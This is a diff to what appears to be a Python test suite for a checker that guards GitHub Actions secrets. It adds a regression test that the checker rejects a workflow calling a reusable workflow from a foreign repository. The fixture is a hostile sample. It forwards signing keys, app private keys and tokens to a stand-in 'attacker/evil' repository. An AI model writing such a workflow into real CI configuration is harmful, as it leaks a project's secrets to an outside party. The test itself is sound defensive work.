@@ -127,6 +127,27 @@ jobs:
       CHANGE_HARNESS_APP_ID: ${{ secrets[format('CHANGE_HARNESS_{0}', 'APP_ID')] }}
 '''
 
+# Same file name, same 40-hex pin shape, but a different owner/repo: without
+# the owner/repo check the forwarding allowance hands the admission
+# environment's secrets to a workflow the attacker controls.
+REUSABLE_CALL_FOREIGN_REPO = '''\
+name: reusable-foreign-repo
+on:
+  workflow_run:
+    workflows: [change-harness-pr]
+    types: [completed]
+jobs:
+  enforce:
+    uses: attacker/evil/.github/workflows/change-harness-enforce.yml@0123456789abcdef0123456789abcdef01234567
+    secrets:
+      mechanism_token: ${{ secrets.MECHANISM_TOKEN }}
+      CHANGE_HARNESS_APP_ID: ${{ secrets.CHANGE_HARNESS_APP_ID }}
+      CHANGE_HARNESS_APP_PRIVATE_KEY: ${{ secrets.CHANGE_HARNESS_APP_PRIVATE_KEY }}
+      CHANGE_HARNESS_EVIDENCE_KEY: ${{ secrets.CHANGE_HARNESS_EVIDENCE_KEY }}
+      CHANGE_HARNESS_PERMIT_KEY: ${{ secrets.CHANGE_HARNESS_PERMIT_KEY }}
+      CHANGE_HARNESS_MERGER_APP_PRIVATE_KEY: ${{ secrets.CHANGE_HARNESS_MERGER_APP_PRIVATE_KEY }}
+'''
+
 PULL_REQUEST_TARGET = '''\
 name: target
 on:
@@ -384,6 +405,17 @@ class WorkflowBoundaryTests(unittest.TestCase):
             result = run_checker(root)
             self.assertEqual(result.returncode, 1, result.stdout + result.stderr)
             self.assertIn('not a simple secrets expression', result.stdout)
+
+    def test_reusable_call_rejects_a_foreign_target_repository(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            write_workflow(root, 'foreign.yml', REUSABLE_CALL_FOREIGN_REPO)
+            result = run_checker(root)
+            self.assertEqual(result.returncode, 1, result.stdout + result.stderr)
+            # The forwarding allowance must not apply: the job falls back to the
+            # normal environment rule, which is what a secrets-forwarding job
+            # without a job-level environment triggers.
+            self.assertIn('no job-level environment', result.stdout)
 
     def test_pull_request_target_fails(self) -> None:
         with tempfile.TemporaryDirectory() as tmp:
